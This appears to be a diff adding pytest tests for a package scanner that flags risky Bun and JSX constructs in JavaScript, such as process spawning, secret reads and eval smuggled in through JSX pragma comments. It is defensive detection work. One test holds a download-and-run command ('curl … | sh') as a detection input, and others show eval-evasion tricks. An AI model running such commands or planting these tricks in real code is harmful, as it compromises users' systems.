@@ -1,0 +1,133 @@
+"""What Bun lets code do that Node does not: functions of its own, and comments that count."""
+
+import pytest
+
+from boomstack.features.js_ast import analyse_js
+from boomstack.features.schema import (
+    KIND_DYNAMIC_FUNCTION,
+    KIND_DYNAMIC_NAME,
+    KIND_ENV,
+    KIND_EVAL,
+    KIND_MODULE,
+    KIND_REMOTE_COMMAND,
+    KIND_SENSITIVE_PATH,
+)
+
+PROCESS = (KIND_MODULE, "child_process")
+
+
+def seen(source, name="a.js", for_bun=True, **options):
+    analysis = analyse_js(f"package/{name}", source, for_bun=for_bun, **options)
+    return {(o.kind, o.detail) for o in analysis.observations} - {(KIND_MODULE, "bun")}
+
+
+@pytest.mark.parametrize(
+    ("source", "expected"),
+    [
+        ("Bun.spawn(['a'])", {PROCESS}),
+        ("globalThis.Bun['spawn' + 'Sync'](['a'])", {PROCESS}),
+        ("await Bun.$`ls`", {PROCESS}),
+        ("import { $ as sh } from 'bun'", {PROCESS}),
+        ("import { 'spawn' as go } from 'bun'", {PROCESS}),
+        ("import * as b from 'bun'", {PROCESS}),
+        ("import b from 'bun'", {PROCESS}),
+        ("const { spawn: go = 1 } = Bun", {PROCESS}),
+        ("const { ['spawn']: go } = Bun", {PROCESS}),
+        ("const { version, ...rest } = Bun", {PROCESS}),
+        ("const { $ } = require('bun')", {PROCESS}),
+        ("const { $ } = await import('bun')", {PROCESS}),
+        ("require('bun').spawn(['a'])", {PROCESS}),
+        ("use(require('bun'))", {PROCESS}),
+        ("import { dlopen } from 'bun:ffi'", {PROCESS, (KIND_MODULE, "bun:ffi")}),
+        ("Bun.connect({})", {(KIND_MODULE, "net")}),
+        ("Bun.file('x')", {(KIND_MODULE, "fs")}),
+        ("Bun.gunzipSync(x)", {(KIND_MODULE, "zlib")}),
+        ("Bun.env.TOKEN", {(KIND_ENV, "")}),
+        ("import.meta.env.TOKEN", {(KIND_ENV, "")}),
+        ("Bun.secrets.get({})", {(KIND_SENSITIVE_PATH, "Bun.secrets")}),
+        ("Bun.plugin({})", {(KIND_DYNAMIC_FUNCTION, "Bun.plugin")}),
+        ("new ShadowRealm().evaluate(x)", {(KIND_DYNAMIC_FUNCTION, "ShadowRealm")}),
+        # Nothing worth a note.
+        ("typeof Bun !== 'undefined' && Bun.version", set()),
+        ("const { Glob, version } = require('bun')", set()),
+        ("const { Glob } = await import('bun')", set()),
+        ("import { type Server, Glob } from 'bun'", set()),
+        ("other.spawn(['a']); my.env.TOKEN", set()),
+    ],
+)
+def test_functions_of_bun(source, expected):
+    assert seen(source, "a.mjs") == expected
+
+
+@pytest.mark.parametrize("source", ["Bun.spawn(['a'])", "Bun.secrets", "Bun.plugin({})"])
+def test_they_only_count_in_a_scan_for_bun(source):
+    assert seen(source) != set()
+    assert seen(source, for_bun=False) == set()
+    assert seen(source, use_tree=False) != set()
+    assert seen(source, use_tree=False, for_bun=False) == set()
+
+
+@pytest.mark.parametrize("call", ["Bun.$", "$"])
+def test_the_shell_of_bun_can_download_and_run(call):
+    command = " ".join(["curl", "https://example.test/a", "|", "sh"])
+    assert (KIND_REMOTE_COMMAND, "$") in seen(f"{call}`{command}`")
+
+
+@pytest.mark.parametrize(
+    ("pragma", "expected"),
+    [
+        ("/** @jsx eval */", (KIND_EVAL, "")),
+        ("// @jsx globalThis['eval']", (KIND_EVAL, "")),
+        ("/* @jsx ev\\u0061l*/", (KIND_EVAL, "")),
+        ("/** @jsxFrag (0,eval) */", (KIND_EVAL, "")),
+        ("/** @jsx require */", (KIND_DYNAMIC_NAME, "require")),
+        ("/** @jsx (Bun.spawn(['a']),h) */", PROCESS),
+    ],
+)
+def test_a_comment_can_choose_what_jsx_calls(pragma, expected):
+    assert expected in seen(f"{pragma}\nconst a = <b/>;", "a.jsx")
+    assert expected not in seen(f"{pragma}\nconst a = 1;", "a.jsx")
+    assert expected not in seen(f"{pragma}\nconst a = <b/>;", "a.jsx", for_bun=False)
+
+
+@pytest.mark.parametrize(
+    "pragma", ["/** @jsx h */", "// @jsx React.createElement", "/* the @jsx pragma. */"]
+)
+def test_ordinary_functions_for_jsx_are_not_reported(pragma):
+    for use_tree in (True, False):
+        assert seen(f"{pragma}\nconst a = <b/>;", "a.jsx", use_tree=use_tree) == set()
+
+
+@pytest.mark.parametrize("function", ["eval", "require", "(x,y)", "ev\\u0061l"])
+def test_a_comment_that_chooses_more_than_a_name_is_seen_in_text(function):
+    source = f"/* @jsx {function} */ const a = <b/>;"
+    assert (KIND_DYNAMIC_FUNCTION, "JSX") in seen(source, "a.jsx", use_tree=False)
+
+
+@pytest.mark.parametrize("use_tree", [True, False])
+def test_a_comment_can_name_the_module_for_jsx(use_tree):
+    source = "// @jsxImportSource ./lib\nconst a = <b/>;"
+    analysis = analyse_js("package/a.jsx", source, for_bun=True, use_tree=use_tree)
+    assert "./lib/jsx-dev-runtime" in analysis.relative_requires
+    assert "./lib/jsx-runtime" in analysis.relative_requires
+
+
+def test_jsx_loads_react_by_itself():
+    analysis = analyse_js("package/a.tsx", "const a = <b/>;", for_bun=True)
+    assert "react/jsx-dev-runtime" in analysis.package_requires
+    assert analysis.observations == []
+
+
+@pytest.mark.parametrize("name", ["data.txt", "command"])
+def test_files_with_other_names_can_be_typescript(name):
+    typed = "const a: number = 1; require('net');"
+    for source in (typed, "const a = <any>1; require('net');", "require('net')"):
+        analysis = analyse_js(f"package/{name}", source, for_bun=True)
+        assert not analysis.uncertain
+        assert [o.detail for o in analysis.observations] == ["net"]
+    assert analyse_js(f"package/{name}", "const = = 1", for_bun=True).uncertain
+
+
+def test_many_comments_for_jsx_take_linear_time_as_text():
+    source = "/*@jsx a*/<a/>@jsxImportSource x " * 8_000
+    assert seen(source, "a.jsx", use_tree=False) == set()
